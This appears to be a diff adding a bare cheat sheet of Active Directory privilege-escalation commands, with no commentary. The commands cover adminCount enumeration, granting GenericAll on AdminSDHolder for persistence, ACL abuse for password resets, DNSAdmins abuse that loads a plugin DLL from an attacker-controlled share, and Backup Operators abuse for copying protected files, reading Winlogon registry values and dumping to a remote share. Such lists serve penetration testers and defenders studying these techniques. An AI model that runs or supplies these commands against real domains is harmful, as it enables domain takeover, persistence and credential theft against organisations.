@@ -1,0 +1,36 @@
+netexec ldap 10.10.10.10 -u username -p password --admin-count
+bloodyAD --host 10.10.10.10 -d example.lab -u john -p pass123 get search --filter '(admincount=1)' --attr sAMAccountName
+python ldapdomaindump.py -u example.com\john -p pass123 -d ';' 10.10.10.10
+jq -r '.[].attributes | select(.adminCount == [1]) | .sAMAccountName[]' domain_users.json
+Get-ADUser -LDAPFilter "(objectcategory=person)(samaccountname=*)(admincount=1)"
+Get-ADGroup -LDAPFilter "(objectcategory=group) (admincount=1)"
+([adsisearcher]"(AdminCount=1)").findall()
+bloodyAD --host 10.10.10.10 -d example.lab -u john -p pass123 add genericAll 'CN=AdminSDHolder,CN=System,DC=example,DC=lab' john
+bloodyAD --host 10.10.10.10 -d example.lab -u john -p pass123 remove genericAll 'CN=AdminSDHolder,CN=System,DC=example,DC=lab' john
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,DC=domain,DC=local' -PrincipalIdentity username -Rights All -Verbose
+Add-ObjectACL -TargetSamAccountName toto -PrincipalSamAccountName titi -Rights ResetPassword
+Add-ObjectAcl -TargetADSprefix 'CN=AdminSDHolder,CN=System' -PrincipalSamAccountName toto -Verbose -Rights All
+bloodyAD --host 10.10.10.10 -d example.lab -u john -p pass123 get object DNSAdmins --attr msds-memberTransitive
+Get-NetGroupMember -GroupName "DNSAdmins"
+Get-ADGroupMember -Identity DNSAdmins
+dnscmd <servername> /config /serverlevelplugindll \\attacker_IP\dll\mimilib.dll
+dnscmd 10.10.10.11 /config /serverlevelplugindll \\10.10.10.10\exploit\privesc.dll
+$dnsettings = Get-DnsServerSetting -ComputerName <servername> -Verbose -All
+$dnsettings.ServerLevelPluginDll = "\attacker_IP\dll\mimilib.dll"
+Set-DnsServerSetting -InputObject $dnsettings -ComputerName <servername> -Verbose
+Get-ItemProperty HKLM:\SYSTEM\CurrentControlSet\Services\DNS\Parameters\ -Name ServerLevelPluginDll
+sc \\dc01 stop dns
+sc \\dc01 start dns
+bloodyAD --host 10.10.10.10 -d example.lab -u john -p pass123 get object "Backup Operators" --attr msds-memberTransitive
+PowerView> Get-NetGroupMember -Identity "Backup Operators" -Recurse
+Import-Module .\SeBackupPrivilegeUtils.dll
+Import-Module .\SeBackupPrivilegeCmdLets.dll
+Set-SeBackupPrivilege
+Get-SeBackupPrivilege
+Copy-FileSeBackupPrivilege C:\Users\Administrator\flag.txt C:\Users\Public\flag.txt -Overwrite
+$reg = [Microsoft.Win32.RegistryKey]::OpenRemoteBaseKey('LocalMachine', 'dc.htb.local',[Microsoft.Win32.RegistryView]::Registry64)
+$winlogon = $reg.OpenSubKey('SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon')
+$winlogon.GetValueNames() | foreach {"$_ : $(($winlogon).GetValue($_))"}
+nxc smb 10.10.10.10 -u user -p password -M backup_operator
+.\BackupOperatorToDA.exe -t \\dc1.lab.local -u user -p pass -d domain -o \\10.10.10.10\SHARE\
+.\BackupOperatorToolkit.exe DUMP \\PATH\To\Dump \\TARGET.DOMAIN.DK
